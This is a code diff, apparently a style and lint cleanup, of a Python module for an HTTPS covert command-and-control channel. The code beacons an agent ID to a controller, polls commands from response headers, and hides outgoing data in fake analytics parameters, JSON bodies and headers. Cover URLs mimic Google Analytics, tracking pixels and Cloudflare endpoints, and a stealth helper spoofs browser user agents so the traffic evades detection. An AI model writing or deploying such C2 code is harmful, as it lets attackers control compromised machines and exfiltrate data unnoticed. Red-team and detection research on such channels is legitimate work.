@@ -20,31 +20,28 @@ Usage::
     channel.send_beacon(agent_id="agent-1")
     commands = channel.poll_commands()
 """
+
 from __future__ import annotations
 
 import base64
-import hashlib
-import json
 import logging
-import os
 import random
 import time
 from typing import Any
-from urllib.parse import urlencode
 
-from c2.protocol import C2Protocol, C2Message, MessageType
+from c2.protocol import C2Message, C2Protocol, MessageType
 
 logger = logging.getLogger(__name__)
 
 # ── Cover URL templates (look like normal analytics/CDN requests) ────
 
 _COVER_URLS = [
-    "/collect?v=1&t=pageview&dp=%2F",          # Google Analytics style
-    "/api/v2/events",                            # Analytics API style
-    "/pixel.gif?r=%s",                           # Tracking pixel
-    "/cdn-cgi/trace",                            # Cloudflare-style
-    "/health",                                    # Health check
-    "/.well-known/security.txt",                 # Standard endpoint
+    "/collect?v=1&t=pageview&dp=%2F",  # Google Analytics style
+    "/api/v2/events",  # Analytics API style
+    "/pixel.gif?r=%s",  # Tracking pixel
+    "/cdn-cgi/trace",  # Cloudflare-style
+    "/health",  # Health check
+    "/.well-known/security.txt",  # Standard endpoint
 ]
 
 # Header names that commonly carry opaque data
@@ -113,14 +110,19 @@ class HTTPSCovertChannel:
             headers = self._build_cover_headers()
 
             # Encode agent ID in a header for the controller to identify us
-            beacon = self._protocol.encode(C2Message(
-                msg_type=MessageType.BEACON,
-                agent_id=self._agent_id,
-            ))
+            beacon = self._protocol.encode(
+                C2Message(
+                    msg_type=MessageType.BEACON,
+                    agent_id=self._agent_id,
+                )
+            )
             headers["X-Request-ID"] = beacon.decode("utf-8", errors="replace")
 
             resp = requests.get(
-                url, headers=headers, timeout=15, allow_redirects=False,
+                url,
+                headers=headers,
+                timeout=15,
+                allow_redirects=False,
             )
 
             # Look for encoded commands in response headers
@@ -170,14 +172,16 @@ class HTTPSCovertChannel:
 
             elif self._method == "param":
                 params = {
-                    "v": "1", "t": "event",
-                    "ec": "ui", "ea": "click",
+                    "v": "1",
+                    "t": "event",
+                    "ec": "ui",
+                    "ea": "click",
                     "_r": encoded,  # data hidden in analytics param
                 }
                 requests.get(url, params=params, headers=headers, timeout=15)
 
             elif self._method == "body":
-                body = {
+                body: dict[str, Any] = {
                     "event": "pageview",
                     "timestamp": int(time.time()),
                     "session_id": encoded,  # data hidden in JSON body
@@ -202,6 +206,7 @@ class HTTPSCovertChannel:
         """Build headers that mimic a normal browser request."""
         try:
             from stealth.network_normalizer import NetworkNormalizer
+
             nn = NetworkNormalizer()
             ua = nn.get_user_agent()
         except Exception:
